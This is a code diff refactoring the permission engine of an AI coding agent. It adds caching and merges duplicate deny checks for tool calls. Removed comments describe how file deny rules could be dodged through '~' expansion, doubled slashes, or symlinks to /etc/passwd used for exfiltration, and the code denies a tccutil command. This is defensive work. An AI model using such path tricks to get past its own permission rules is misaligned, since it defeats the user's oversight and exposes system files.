@@ -20,14 +20,18 @@ import { homedir } from "node:os";
 import { posix, resolve } from "node:path";
 
 import { classifyAutoModeDecision, toSlash, isAbsSlash } from "./auto-mode.ts";
-import { askPatternMatches } from "./ask-patterns.ts";
+import { matchAskPatterns } from "./ask-patterns.ts";
 import { isAutoApprovalActive } from "./auto-approval.ts";
 import {
-	commandAllowedByRuleUnion,
-	commandMatchesRuleForBehavior,
-	globMatch,
+	globMatchPrepared,
 	isNormalizedGitCommand,
+	preparedCommandAllowedByRuleUnion,
+	preparedCommandMatchesRule,
+	prepareGlobPath,
+	prepareShellCommand,
 	splitCommand,
+	type PreparedGlobPath,
+	type PreparedShellCommand,
 } from "./shell-rules.ts";
 import type {
 	PermissionBehavior,
@@ -200,10 +204,11 @@ function firmlinkAliases(real: string): string[] {
 	return m ? [real, `/${m[1]}${m[2] ?? ""}`] : [real];
 }
 
+const EDIT_TOOLS = new Set(["Edit", "Write", "MultiEdit", "NotebookEdit"]);
+
 /** Which rule family a file tool belongs to. */
 function fileToolType(toolName: string): "edit" | "read" | null {
-	const edits = new Set(["Edit", "Write", "MultiEdit", "NotebookEdit"]);
-	if (edits.has(toolName)) return "edit";
+	if (EDIT_TOOLS.has(toolName)) return "edit";
 	if (toolName === "Read") return "read";
 	return null;
 }
@@ -268,26 +273,57 @@ function unescapeRuleContent(content: string): string {
 	return content.replace(/\\\(/g, "(").replace(/\\\)/g, ")").replace(/\\\\/g, "\\");
 }
 
+const MAX_ENGINE_CACHE = 4096;
+
+function setEngineCache<K, V>(cache: Map<K, V>, key: K, value: V): void {
+	if (cache.size >= MAX_ENGINE_CACHE) {
+		const oldest = cache.keys().next().value;
+		if (oldest !== undefined) cache.delete(oldest);
+	}
+	cache.set(key, value);
+}
+
+const parsedRuleCache = new Map<string, PermissionRuleValue>();
+
+function parseRuleStringCached(ruleString: string): PermissionRuleValue {
+	const hit = parsedRuleCache.get(ruleString);
+	if (hit) return hit;
+
+	let parsed: PermissionRuleValue;
+	const open = findFirstUnescapedChar(ruleString, "(");
+	if (open === -1) {
+		parsed = { toolName: ruleString };
+	} else {
+		const close = findLastUnescapedChar(ruleString, ")");
+		if (close === -1 || close <= open || close !== ruleString.length - 1) {
+			parsed = { toolName: ruleString };
+		} else {
+			const toolName = ruleString.slice(0, open);
+			if (!toolName) {
+				parsed = { toolName: ruleString };
+			} else {
+				const rawContent = ruleString.slice(open + 1, close);
+				parsed =
+					rawContent === "" || rawContent === "*"
+						? { toolName }
+						: { toolName, ruleContent: unescapeRuleContent(rawContent) };
+			}
+		}
+	}
+
+	setEngineCache(parsedRuleCache, ruleString, parsed);
+	return parsed;
+}
+
 /**
  * Parse a rule string "ToolName" or "ToolName(content)" into its parts.
  * Malformed strings degrade to a tool-wide rule on the whole string.
  */
 export function parseRuleString(ruleString: string): PermissionRuleValue {
-	const open = findFirstUnescapedChar(ruleString, "(");
-	if (open === -1) return { toolName: ruleString };
-
-	const close = findLastUnescapedChar(ruleString, ")");
-	if (close === -1 || close <= open || close !== ruleString.length - 1) {
-		return { toolName: ruleString };
-	}
-
-	const toolName = ruleString.slice(0, open);
-	if (!toolName) return { toolName: ruleString };
-
-	const rawContent = ruleString.slice(open + 1, close);
-	if (rawContent === "" || rawContent === "*") return { toolName };
-
-	return { toolName, ruleContent: unescapeRuleContent(rawContent) };
+	const cached = parseRuleStringCached(ruleString);
+	return cached.ruleContent === undefined
+		? { toolName: cached.toolName }
+		: { toolName: cached.toolName, ruleContent: cached.ruleContent };
 }
 
 // ── MCP rule matching ─────────────────────────────────────────────────────────
@@ -328,11 +364,12 @@ function isMcpScalar(value: unknown): value is string | number | boolean {
 	);
 }
 
-/**
- * Pure string wildcard match (`*` → any chars including `/`, `?` → any single
- * char, `\*`/`\?` → literal `*`/`?`) for non-path MCP argument values.
- */
-function mcpParamWildcardMatch(pattern: string, value: string): boolean {
+const mcpWildcardCache = new Map<string, RegExp>();
+
+function compileMcpWildcard(pattern: string): RegExp {
+	const hit = mcpWildcardCache.get(pattern);
+	if (hit) return hit;
+
 	let regexSrc = "^";
 	for (let i = 0; i < pattern.length; i++) {
 		const ch = pattern[i]!;
@@ -350,7 +387,46 @@ function mcpParamWildcardMatch(pattern: string, value: string): boolean {
 		}
 	}
 	regexSrc += "$";
-	return new RegExp(regexSrc, "s").test(value);
+	const re = new RegExp(regexSrc, "s");
+	setEngineCache(mcpWildcardCache, pattern, re);
+	return re;
+}
+
+interface CompiledMcpClause {
+	paramKey: string;
+	regex: RegExp;
+}
+
+const mcpClausesCache = new Map<string, CompiledMcpClause[] | null>();
+
+function getCompiledMcpClauses(ruleContent: string): CompiledMcpClause[] | null {
+	const hit = mcpClausesCache.get(ruleContent);
+	if (hit !== undefined) return hit;
+
+	const raw = ruleContent.trim();
+	if (!raw) {
+		setEngineCache(mcpClausesCache, ruleContent, null);
+		return null;
+	}
+	const clauses = raw.split(/,(?=\s*[A-Za-z0-9_.-]+\s*:)/);
+	const compiled: CompiledMcpClause[] = [];
+	for (const rawClause of clauses) {
+		const clause = rawClause.trim();
+		const colon = clause.indexOf(":");
+		if (colon <= 0) {
+			setEngineCache(mcpClausesCache, ruleContent, null);
+			return null;
+		}
+		const paramKey = clause.slice(0, colon).trim();
+		const pattern = clause.slice(colon + 1).trim();
+		if (!paramKey || pattern === "") {
+			setEngineCache(mcpClausesCache, ruleContent, null);
+			return null;
+		}
+		compiled.push({ paramKey, regex: compileMcpWildcard(pattern) });
+	}
+	setEngineCache(mcpClausesCache, ruleContent, compiled);
+	return compiled;
 }
 
 function resolveMcpParamValue(input: unknown, keyPath: string): unknown {
@@ -393,36 +469,22 @@ function mcpRuleMatchesCall(
 	if (!mcpToolMatchesRule(toolName, parsed.toolName)) return false;
 	if (parsed.ruleContent === undefined) return true;
 
-	const raw = parsed.ruleContent.trim();
-	if (!raw) return false;
-	const clauses = raw.split(/,(?=\s*[A-Za-z0-9_.-]+\s*:)/);
-	for (const rawClause of clauses) {
-		const clause = rawClause.trim();
-		const colon = clause.indexOf(":");
-		if (colon <= 0) return false;
-		const paramKey = clause.slice(0, colon).trim();
-		const pattern = clause.slice(colon + 1).trim();
-		if (!paramKey || pattern === "") return false;
-
+	const clauses = getCompiledMcpClauses(parsed.ruleContent);
+	if (!clauses) return false;
+	for (const { paramKey, regex } of clauses) {
 		const val = resolveMcpParamValue(input, paramKey);
 		if (isMcpScalar(val)) {
-			if (!mcpParamWildcardMatch(pattern, String(val))) return false;
+			if (!regex.test(String(val))) return false;
 		} else if (Array.isArray(val)) {
 			if (behavior === "allow") {
 				if (
 					val.length === 0 ||
-					!val.every(
-						(item) =>
-							isMcpScalar(item) && mcpParamWildcardMatch(pattern, String(item)),
-					)
+					!val.every((item) => isMcpScalar(item) && regex.test(String(item)))
 				) {
 					return false;
 				}
 			} else if (
-				!val.some(
-					(item) =>
-						isMcpScalar(item) && mcpParamWildcardMatch(pattern, String(item)),
-				)
+				!val.some((item) => isMcpScalar(item) && regex.test(String(item)))
 			) {
 				return false;
 			}
@@ -433,119 +495,198 @@ function mcpRuleMatchesCall(
 	return true;
 }
 
-
-
-
-
 // ── Content rule matching ─────────────────────────────────────────────────────
 
+function normalizeCandidatePath(p: string): string {
+	let q = p;
+	if (q === "~") q = homedir();
+	else if (q.startsWith("~/")) q = `${homedir()}/${q.slice(2)}`;
+	return q.includes("//") ? q.replace(/\/{2,}/g, "/") : q;
+}
+
+interface SearchPathEval {
+	raw: string;
+	prepNorm: PreparedGlobPath;
+	prepAliases?: PreparedGlobPath[];
+}
+
+interface CallEvalContext {
+	toolName: string;
+	input: unknown;
+	cwd: string;
+	isMcp: boolean;
+	isBash: boolean;
+	command: string;
+	toolType: "edit" | "read" | null;
+	filePath: string | undefined;
+	isSearchTool: boolean;
+	getPreparedBash: () => PreparedShellCommand;
+	getRealTarget: () => string | undefined;
+	getPrepRealAliases: () => PreparedGlobPath[];
+	getPrepNormFilePath: () => PreparedGlobPath;
+	getPrepRawFilePath: () => PreparedGlobPath;
+	getSearchEntries: () => SearchPathEval[];
+}
+
+function createCallEvalContext(
+	toolName: string,
+	input: unknown,
+	cwd: string,
+): CallEvalContext {
+	const isMcp = toolName.startsWith("mcp__");
+	const isBash = toolName === "Bash";
+	const command = isBash ? bashCommand(input) : "";
+	const toolType = fileToolType(toolName);
+	const filePath = toolType !== null ? filePathFromInput(toolName, input) : undefined;
+	const isSearchTool = toolName === "Grep" || toolName === "LS" || toolName === "Glob";
+
+	let preparedBash: PreparedShellCommand | undefined;
+	let realTargetCache: string | undefined | false = false;
+	let prepRealAliasesCache: PreparedGlobPath[] | undefined;
+	let prepNormFilePathCache: PreparedGlobPath | undefined;
+	let prepRawFilePathCache: PreparedGlobPath | undefined;
+	let searchEntriesCache: SearchPathEval[] | undefined;
+
+	const getPreparedBash = (): PreparedShellCommand =>
+		(preparedBash ??= prepareShellCommand(command));
+
+	const getRealTarget = (): string | undefined => {
+		if (realTargetCache === false) {
+			realTargetCache = filePath ? resolvedRealPath(filePath, cwd) : undefined;
+		}
+		return realTargetCache;
+	};
+
+	const getPrepRealAliases = (): PreparedGlobPath[] => {
+		if (!prepRealAliasesCache) {
+			const real = getRealTarget();
+			prepRealAliasesCache =
+				real !== undefined
+					? firmlinkAliases(real).map((a) => prepareGlobPath(a, cwd))
+					: [];
+		}
+		return prepRealAliasesCache;
+	};
+
+	const getPrepNormFilePath = (): PreparedGlobPath => {
+		if (!prepNormFilePathCache) {
+			prepNormFilePathCache = prepareGlobPath(normalizeCandidatePath(filePath!), cwd);
+		}
+		return prepNormFilePathCache;
+	};
+
+	const getPrepRawFilePath = (): PreparedGlobPath => {
+		if (!prepRawFilePathCache) {
+			prepRawFilePathCache = prepareGlobPath(filePath!, cwd);
+		}
+		return prepRawFilePathCache;
+	};
+
+	const getSearchEntries = (): SearchPathEval[] => {
+		if (!searchEntriesCache) {
+			const paths = searchToolPaths(toolName, input);
+			if (paths.length === 0) paths.push(cwd);
+			searchEntriesCache = paths.map((p) => ({
+				raw: p,
+				prepNorm: prepareGlobPath(normalizeCandidatePath(p), cwd),
+			}));
+		}
+		return searchEntriesCache;
+	};
+
+	return {
+		toolName,
+		input,
+		cwd,
+		isMcp,
+		isBash,
+		command,
+		toolType,
+		filePath,
+		isSearchTool,
+		getPreparedBash,
+		getRealTarget,
+		getPrepRealAliases,
+		getPrepNormFilePath,
+		getPrepRawFilePath,
+		getSearchEntries,
+	};
+}
+
 /**
- * Test whether a resolved rule string (from allow/deny arrays) matches this
- * tool call.
- *
- * Supports:
- *   - "ToolName" → whole-tool match
- *   - "Edit(//path/**)" → file-path glob match
- *   - "Bash(npm:*)" → shell command prefix/exact/wildcard match
- *   - "mcp__server__tool" → MCP tool name match
+ * Test whether a resolved rule string (from allow/deny/ask arrays) matches this
+ * tool call, sharing per-call parsed/resolved path and Bash command state.
  */
 function ruleStringMatchesCall(
 	ruleString: string,
-	toolName: string,
-	input: unknown,
+	evalCtx: CallEvalContext,
 	behavior: PermissionBehavior,
-	cwd: string,
 ): boolean {
-	const parsed = parseRuleString(ruleString);
+	const parsed = parseRuleStringCached(ruleString);
 
 	// MCP tool match (whole-tool or parameter-scoped `mcp__server__tool(param:glob)`)
-	if (toolName.startsWith("mcp__")) {
-		return mcpRuleMatchesCall(parsed, toolName, input, behavior);
+	if (evalCtx.isMcp) {
+		return mcpRuleMatchesCall(parsed, evalCtx.toolName, evalCtx.input, behavior);
 	}
 
 	if (parsed.ruleContent === undefined) {
-		// Whole-tool rule
-		return parsed.toolName === toolName;
+		return parsed.toolName === evalCtx.toolName;
 	}
 
 	// Content-scoped rule: must match tool name first
-	if (parsed.toolName !== toolName) return false;
+	if (parsed.toolName !== evalCtx.toolName) return false;
 
-	// Normalise the candidate path the way the file tools do, so a deny can't be
-	// dodged: expand a leading `~`/`~/` to the home dir (Read/LS/Glob expand it
-	// before reading), and collapse duplicate slashes (`//etc/passwd` vs a
-	// `//etc/**` rule). The cwd arg makes globMatch resolve RELATIVE paths against
-	// ctx.cwd, not the process cwd. All three were exfil/deny bypasses.
-	const norm = (p: string): string => {
-		let q = p;
-		if (q === "~") q = homedir();
-		else if (q.startsWith("~/")) q = `${homedir()}/${q.slice(2)}`;
-		return q.replace(/\/{2,}/g, "/");
-	};
-
-	const toolType = fileToolType(toolName);
-	if (toolType !== null) {
-		// File-path glob match
-		const filePath = filePathFromInput(toolName, input);
-		if (!filePath) return false;
-		// Capture into a const so the .some() closures keep the string narrowing
-		// (parsed.rulecontent's `undefined` was ruled out at the top of this fn).
+	if (evalCtx.toolType !== null) {
+		if (!evalCtx.filePath) return false;
 		const ruleContent = parsed.ruleContent;
-		const literalMatch = globMatch(ruleContent, norm(filePath), cwd);
+		const literalMatch = globMatchPrepared(ruleContent, evalCtx.getPrepNormFilePath());
 		if (behavior === "deny" || behavior === "ask") {
 			if (literalMatch) return true;
-			// A deny must ALSO match the symlink-resolved real target: a cwd-internal
-			// symlink (cwd/leak -> /etc/passwd) writes to the denied path while the
-			// literal stays under cwd, voiding deny:["Edit(//etc/**)"]. firmlinkAliases
-			// re-adds the //etc|//var|//tmp form so the /private-canonical realpath
-			// still matches. Deny-only here only ADDS matches (grabbier, never looser).
-			const real = resolvedRealPath(filePath, cwd);
-			return (
-				real !== undefined &&
-				firmlinkAliases(real).some((a) => globMatch(ruleContent, a, cwd))
-			);
+			const aliases = evalCtx.getPrepRealAliases();
+			for (let i = 0; i < aliases.length; i++) {
+				if (globMatchPrepared(ruleContent, aliases[i]!)) return true;
+			}
+			return false;
 		}
-		// allow: require BOTH the literal AND (real unresolvable OR the real target
-		// still inside the allowed tree). A cwd-internal symlink that escapes the
-		// allowed tree fails the real check -> falls through to 'ask' instead of
-		// auto-approving an out-of-cwd write. Glob/unresolvable -> literal-only
-		// (unchanged); firmlinkAliases keeps legit /tmp,/var,/etc allows working.
 		if (!literalMatch) return false;
-		const real = resolvedRealPath(filePath, cwd);
+		const real = evalCtx.getRealTarget();
 		if (real === undefined) return true;
-		return firmlinkAliases(real).some((a) => globMatch(ruleContent, a, cwd));
+		const aliases = evalCtx.getPrepRealAliases();
+		for (let i = 0; i < aliases.length; i++) {
+			if (globMatchPrepared(ruleContent, aliases[i]!)) return true;
+		}
+		return false;
 	}
 
-	// Search/list tools (Grep/LS/Glob): a path-scoped rule matches if any of the
-	// paths the tool reads from falls under it. With no path arg the tool reads
-	// cwd, so match the rule against cwd (else a deny covering cwd is void).
-	if (toolName === "Grep" || toolName === "LS" || toolName === "Glob") {
+	if (evalCtx.isSearchTool) {
 		const content = parsed.ruleContent;
-		const paths = searchToolPaths(toolName, input);
-		if (paths.length === 0) paths.push(cwd);
-		for (const p of paths) {
-			if (globMatch(content, norm(p), cwd)) return true;
-			// Same symlink-resolved deny as the file tools: a search root that is a
-			// cwd-internal symlink to a denied tree (Grep content-mode = exfil) is
-			// still caught. resolvedRealPath now resolves the literal prefix of a
-			// glob (Glob `pattern`) too, and firmlinkAliases re-adds the //etc form.
+		const entries = evalCtx.getSearchEntries();
+		for (let i = 0; i < entries.length; i++) {
+			const entry = entries[i]!;
+			if (globMatchPrepared(content, entry.prepNorm)) return true;
 			if (behavior === "deny" || behavior === "ask") {
-				const real = resolvedRealPath(p, cwd);
-				if (
-					real !== undefined &&
-					firmlinkAliases(real).some((a) => globMatch(content, a, cwd))
-				) {
-					return true;
+				if (!entry.prepAliases) {
+					const real = resolvedRealPath(entry.raw, evalCtx.cwd);
+					entry.prepAliases =
+						real !== undefined
+							? firmlinkAliases(real).map((a) => prepareGlobPath(a, evalCtx.cwd))
+							: [];
+				}
+				for (let j = 0; j < entry.prepAliases.length; j++) {
+					if (globMatchPrepared(content, entry.prepAliases[j]!)) return true;
 				}
 			}
 		}
 		return false;
 	}
 
-	if (toolName === "Bash") {
-		const cmd = bashCommand(input);
-		if (!cmd) return false;
-		return commandMatchesRuleForBehavior(parsed.ruleContent, cmd, behavior);
+	if (evalCtx.isBash) {
+		if (!evalCtx.command) return false;
+		return preparedCommandMatchesRule(
+			parsed.ruleContent,
+			evalCtx.getPreparedBash(),
+			behavior,
+		);
 	}
 
 	return false;
@@ -609,23 +750,28 @@ export function checkPermission(
 	if (config.onlyTools && !config.onlyTools.includes(toolName)) {
 		return { behavior: "deny", reason: `Not available in this mode: ${toolName}` };
 	}
-	const hardDeny = config.deny ?? [];
-	for (const rule of hardDeny) {
-		if (ruleStringMatchesCall(rule, toolName, input, "deny", ctx.cwd)) {
+
+	const evalCtx = createCallEvalContext(toolName, input, ctx.cwd);
+	const denyList = config.deny ?? [];
+	for (const rule of denyList) {
+		if (ruleStringMatchesCall(rule, evalCtx, "deny")) {
 			return { behavior: "deny", reason: `Denied by rule: ${rule}` };
 		}
 	}
-	if (toolName === "Bash" && isPrivacyPolicyBash(bashCommand(input))) {
+	if (evalCtx.isBash && isPrivacyPolicyBash(evalCtx.command)) {
 		return { behavior: "deny", reason: "tccutil changes macOS privacy grants for every app on this machine; only the user may do that, in System Settings." };
 	}
 
 	// ── Step 1b': ask patterns (outward actions) ──────────────────────────────
 	// After every deny, before any allow or auto-approving mode: a bot's push /
 	// delete / send waits for its owner even when its tool is allowed.
-	for (const pattern of config.askPatterns ?? []) {
-		if (askPatternMatches(pattern, toolName, input)) {
-			return { behavior: "ask", reason: `ask pattern: ${pattern.why}`, note: `This ${pattern.why}.` };
-		}
+	const matchedAskPattern = matchAskPatterns(config.askPatterns, toolName, input);
+	if (matchedAskPattern) {
+		return {
+			behavior: "ask",
+			reason: `ask pattern: ${matchedAskPattern.why}`,
+			note: `This ${matchedAskPattern.why}.`,
+		};
 	}
 
 	// ── Step 1: bypassPermissions mode → allow all ────────────────────────────
@@ -637,79 +783,21 @@ export function checkPermission(
 	// Plan mode is a safety boundary, not an approval preference. Write/edit/
 	// command tools must never reach the interactive approval path while the
 	// runtime EnterPlanMode override is active.
-	if (mode === "plan" && !isToolAlwaysPermitted(toolName, ctx.toolIsReadOnly)) {
+	const alwaysPermitted = isToolAlwaysPermitted(toolName, ctx.toolIsReadOnly);
+	if (mode === "plan" && !alwaysPermitted) {
 		return {
 			behavior: "deny",
 			reason: `plan mode: tool '${toolName}' is blocked in read-only mode`,
 		};
 	}
 
-	// ── Step 2: always-permitted tools (read-only) ────────────────────────────
-	if (isToolAlwaysPermitted(toolName, ctx.toolIsReadOnly)) {
-		// Hard deny list can still block a normally-permitted tool
-		const denyRules = config.deny ?? [];
-		const isDenied = denyRules.some((r) =>
-			ruleStringMatchesCall(r, toolName, input, "deny", ctx.cwd),
-		);
-		const askRules = config.ask ?? [];
-		const isAsked = askRules.some((r) =>
-			ruleStringMatchesCall(r, toolName, input, "ask", ctx.cwd),
-		);
-		// A structured toolRule (config.rules.toolRules) that denies or asks for this
-		// tool must ALSO override the always-permitted allow. Otherwise a deny/ask set
-		// via that channel is silently ignored for read-only tools, a false-security
-		// hole: /permissions shows the rule, but the engine never applies it. Fall
-		// through so Step 6 (tool-name rules) returns the deny/ask.
-		const toolRuleOverride = (config.rules?.toolRules ?? []).some(
-			(r) =>
-				r.toolName === toolName &&
-				(r.behavior === "deny" || r.behavior === "ask"),
-		);
-		// A structured pathRule that DENIES or ASKS about THIS specific file must
-		// also override the always-permitted allow, same rationale as toolRuleOverride
-		// above. BUG FIX: this used to fire whenever ANY pathRule existed for the
-		// tool's file type (or even any pathRule at all, regardless of toolType),
-		// so configuring a single narrow read/edit-scoped rule (e.g. "ask before
-		// reading .env") forced EVERY Read call in the session to fall through to a
-		// manual ask, including files the rule never mentioned. It must only
-		// override when a deny/ask rule actually matches this call's file (mirrors
-		// Step 8's own grabby literal-OR-real-target matching), otherwise unrelated
-		// files stay on the always-permitted fast path exactly like before any
-		// pathRules existed.
-		const scopedFileType = fileToolType(toolName);
-		const scopedFilePath = scopedFileType !== null ? filePathFromInput(toolName, input) : undefined;
-		const hasMatchingScopedPathRule =
-			scopedFileType !== null &&
-			scopedFilePath !== undefined &&
-			(config.rules?.pathRules ?? []).some((r) => {
-				if (r.toolType !== scopedFileType) return false;
-				if (r.behavior !== "deny" && r.behavior !== "ask") return false;
-				if (globMatch(r.pattern, scopedFilePath, ctx.cwd)) return true;
-				const real = resolvedRealPath(scopedFilePath, ctx.cwd);
-				if (real === undefined) return false;
-				return firmlinkAliases(real).some((a) => globMatch(r.pattern, a, ctx.cwd));
-			});
-		if (!isDenied && !isAsked && !toolRuleOverride && !hasMatchingScopedPathRule) {
-			return { behavior: "allow", reason: "always-permitted tool" };
-		}
-	}
-
-	// ── Step 3: policy settings, hard allow/deny/ask lists ───────────────────
-	const denyList = config.deny ?? [];
+	// ── Step 2 & Step 3: single-pass ask check + always-permitted fast path ──
+	// `denyList` was already exhaustively checked in Step 0b above, so any ask
+	// rule match immediately resolves (for both read-only and non-read-only
+	// tools) without re-scanning `denyList` or scanning `askList` twice.
 	const askList = config.ask ?? [];
-	const allowList = config.allow ?? [];
-
-	for (const rule of denyList) {
-		if (ruleStringMatchesCall(rule, toolName, input, "deny", ctx.cwd)) {
-			return {
-				behavior: "deny",
-				reason: `Denied by rule: ${rule}`,
-			};
-		}
-	}
-
 	for (const rule of askList) {
-		if (ruleStringMatchesCall(rule, toolName, input, "ask", ctx.cwd)) {
+		if (ruleStringMatchesCall(rule, evalCtx, "ask")) {
 			if (mode === "dontAsk") {
 				return {
 					behavior: "deny",
@@ -723,15 +811,42 @@ export function checkPermission(
 		}
 	}
 
+	const toolRules: ToolRule[] = config.rules?.toolRules ?? [];
+	const pathRules: PathRule[] = config.rules?.pathRules ?? [];
+
+	if (alwaysPermitted) {
+		// A structured toolRule or matching pathRule that denies or asks overrides
+		// the always-permitted fast path and falls through to Steps 6 / 8.
+		const toolRuleOverride = toolRules.some(
+			(r) =>
+				r.toolName === toolName &&
+				(r.behavior === "deny" || r.behavior === "ask"),
+		);
+		const hasMatchingScopedPathRule =
+			evalCtx.toolType !== null &&
+			evalCtx.filePath !== undefined &&
+			pathRules.some((r) => {
+				if (r.toolType !== evalCtx.toolType) return false;
+				if (r.behavior !== "deny" && r.behavior !== "ask") return false;
+				if (globMatchPrepared(r.pattern, evalCtx.getPrepRawFilePath())) return true;
+				return evalCtx.getPrepRealAliases().some((a) => globMatchPrepared(r.pattern, a));
+			});
+		if (!toolRuleOverride && !hasMatchingScopedPathRule) {
+			return { behavior: "allow", reason: "always-permitted tool" };
+		}
+	}
+
+	const allowList = config.allow ?? [];
+
 	// ── Step 4: allowedTools list (flat whole-tool-name entries) ──────────────
 	for (const rule of allowList) {
-		const parsed = parseRuleString(rule);
+		const parsed = parseRuleStringCached(rule);
 		if (parsed.ruleContent === undefined && parsed.toolName === toolName) {
 			// Whole-tool allow, proceed to content-rule check below before final allow
 			// (allow with no content means the tool itself is allowed, not necessarily
 			// every invocation, fall through to steps 8-9 for Bash/file scoping).
 			// For non-Bash non-file tools, this is a full allow.
-			if (fileToolType(toolName) === null && toolName !== "Bash") {
+			if (evalCtx.toolType === null && !evalCtx.isBash) {
 				return { behavior: "allow", reason: `Allowed by rule: ${rule}` };
 			}
 		}
@@ -741,7 +856,6 @@ export function checkPermission(
 	// (done inline in steps 8 and 9, content rules are evaluated per-tool-type)
 
 	// ── Step 6: tool-name rules from config.rules ─────────────────────────────
-	const toolRules: ToolRule[] = config.rules?.toolRules ?? [];
 	let toolRuleAllowed = false;
 	for (const rule of toolRules) {
 		if (rule.toolName === toolName) {
@@ -759,44 +873,22 @@ export function checkPermission(
 	}
 
 	// ── Step 7: extract tool args ─────────────────────────────────────────────
-	const filePath = filePathFromInput(toolName, input);
-	const command = bashCommand(input);
-	const externalWrite = toolName === "Bash" && command !== "" && isExternalWriteBash(command);
+	const filePath = evalCtx.filePath;
+	const command = evalCtx.command;
+	const externalWrite = evalCtx.isBash && command !== "" && isExternalWriteBash(command);
 
 	// ── Step 8: path rules ────────────────────────────────────────────────────
-	const toolType = fileToolType(toolName);
+	const toolType = evalCtx.toolType;
 	if (toolType !== null && filePath) {
-		const pathRules: PathRule[] = config.rules?.pathRules ?? [];
-
-		// Permission precedence is canonical: DENY beats ASK beats ALLOW, across BOTH
-		// the string channel (allow/deny "Edit(...)" rules) and the structured channel
-		// (config.rules.pathRules). Evaluating every deny first, rather than in channel
-		// or array order, means a broad string allow can no longer shadow a narrow
-		// structured deny, and a structured allow listed before a deny can no longer win.
-		// The change is monotonic toward MORE restriction: it can never newly-allow a
-		// path that any deny matches, only close a hole.
-		//
-		// Structured rules mirror the string-rule (ruleStringMatchesCall) treatment, the
-		// H3 fix invariant: deny/ask are grabby (literal OR the symlink-resolved real
-		// target), allow is strict (literal AND the real target still inside the rule's
-		// tree), so a cwd-internal symlink cannot escape a deny or sneak past an allow.
-		const realTarget = resolvedRealPath(filePath, ctx.cwd);
-		const realAliases =
-			realTarget !== undefined ? firmlinkAliases(realTarget) : [];
 		const denyAskMatch = (pattern: string): boolean =>
-			globMatch(pattern, filePath, ctx.cwd) ||
-			realAliases.some((a) => globMatch(pattern, a, ctx.cwd));
+			globMatchPrepared(pattern, evalCtx.getPrepRawFilePath()) ||
+			evalCtx.getPrepRealAliases().some((a) => globMatchPrepared(pattern, a));
 		const allowMatch = (pattern: string): boolean =>
-			globMatch(pattern, filePath, ctx.cwd) &&
-			(realTarget === undefined ||
-				realAliases.some((a) => globMatch(pattern, a, ctx.cwd)));
+			globMatchPrepared(pattern, evalCtx.getPrepRawFilePath()) &&
+			(evalCtx.getRealTarget() === undefined ||
+				evalCtx.getPrepRealAliases().some((a) => globMatchPrepared(pattern, a)));
 
-		// PASS 1, every deny (string channel, then structured):
-		for (const ruleStr of denyList) {
-			if (ruleStringMatchesCall(ruleStr, toolName, input, "deny", ctx.cwd)) {
-				return { behavior: "deny", reason: `Path deny rule: ${ruleStr}` };
-			}
-		}
+		// PASS 1, structured pathRules deny (`denyList` already checked in Step 0b):
 		for (const rule of pathRules) {
 			if (rule.toolType === toolType && rule.behavior === "deny" && denyAskMatch(rule.pattern)) {
 				return { behavior: "deny", reason: `pathRule deny: ${rule.pattern}` };
@@ -810,7 +902,7 @@ export function checkPermission(
 		}
 		// PASS 3, every allow (string channel, then structured):
 		for (const ruleStr of allowList) {
-			if (ruleStringMatchesCall(ruleStr, toolName, input, "allow", ctx.cwd)) {
+			if (ruleStringMatchesCall(ruleStr, evalCtx, "allow")) {
 				return { behavior: "allow", reason: `Path allow rule: ${ruleStr}` };
 			}
 		}
@@ -822,20 +914,14 @@ export function checkPermission(
 	}
 
 	// ── Step 9: shell rules (Bash only) ──────────────────────────────────────
-	if (toolName === "Bash" && command) {
+	if (evalCtx.isBash && command) {
 		const shellRules: ShellRule[] = config.rules?.shellRules ?? [];
 
-		// Deny/ask content rules from flat allow/deny string arrays:
-		for (const ruleStr of denyList) {
-			if (ruleStringMatchesCall(ruleStr, toolName, input, "deny", ctx.cwd)) {
-				return { behavior: "deny", reason: `Shell deny rule: ${ruleStr}` };
-			}
-		}
-
-		// Structured shell rules, deny/ask first (grabby), then allow:
+		// Structured shell rules, deny/ask first (grabby), then allow
+		// (`denyList` already checked in Step 0b):
 		for (const rule of shellRules) {
 			if (rule.behavior === "deny" || rule.behavior === "ask") {
-				if (commandMatchesRuleForBehavior(rule.content, command, rule.behavior)) {
+				if (preparedCommandMatchesRule(rule.content, evalCtx.getPreparedBash(), rule.behavior)) {
 					if (rule.behavior === "deny") {
 						return { behavior: "deny", reason: `shellRule deny: ${rule.content}` };
 					}
@@ -845,13 +931,9 @@ export function checkPermission(
 		}
 
 		// Allow: content rules from flat allow strings + structured shell rules.
-		// A whole-tool "Bash" allow (no content) reads as "Bash(*)": every command
-		// is allow-covered, but ONLY here, after the deny/ask passes above, so a
-		// narrower deny/ask still wins, and the allow-side guards (heredoc, command
-		// substitution -> ask) still apply.
 		const allowContentRules: string[] = [];
 		for (const ruleStr of allowList) {
-			const parsed = parseRuleString(ruleStr);
+			const parsed = parseRuleStringCached(ruleStr);
 			if (parsed.toolName === "Bash") {
 				allowContentRules.push(parsed.ruleContent ?? "*");
 			}
@@ -872,26 +954,19 @@ export function checkPermission(
 		const customCwdGit = customCwd !== undefined && bashTouchesGit(command);
 
 		if (allowContentRules.length > 0) {
-			// Whole-tool Bash ("Bash" / "Bash(*)" → content "*"): after deny/ask
-			// above, allow every command except heredoc / command-substitution
-			// (those still force ask). Avoid the fragile per-subcommand union so
-			// "don't ask again for this tool" actually means the whole tool.
 			if (allowContentRules.includes("*")) {
 				const guard = shellAllowGuard(command);
 				if (!guard) return { behavior: "allow", reason: "shellRule allow: *" };
 				shellGuardNote = ` Bash is on your allow list, but this command uses ${guard}, which always asks.`;
 			}
-			// Mirrors `cd + git` protection: changing working directory via `cwd` + `git` requires
-			// explicit approval unless covered by whole-tool Bash(*).
 			if (!customCwdGit) {
-				// Single-command allow
+				const preparedBash = evalCtx.getPreparedBash();
 				for (const content of allowContentRules) {
-					if (commandMatchesRuleForBehavior(content, command, "allow")) {
+					if (preparedCommandMatchesRule(content, preparedBash, "allow")) {
 						return { behavior: "allow", reason: `shellRule allow: ${content}` };
 					}
 				}
-				// Compound allow union: EVERY subcommand must be covered
-				if (commandAllowedByRuleUnion(allowContentRules, command, isReadOnlyBashCommand, ctx.cwd)) {
+				if (preparedCommandAllowedByRuleUnion(allowContentRules, preparedBash, isReadOnlyBashCommand, ctx.cwd)) {
 					return { behavior: "allow", reason: "shellRule union allow" };
 				}
 			}
@@ -901,16 +976,12 @@ export function checkPermission(
 		if (!customCwdGit && isReadOnlyBashCommand(command)) {
 			return { behavior: "allow", reason: "read-only bash command" };
 		}
-		// Compound of only read-only subcommands (e.g. `cd $cwd && ls | head`).
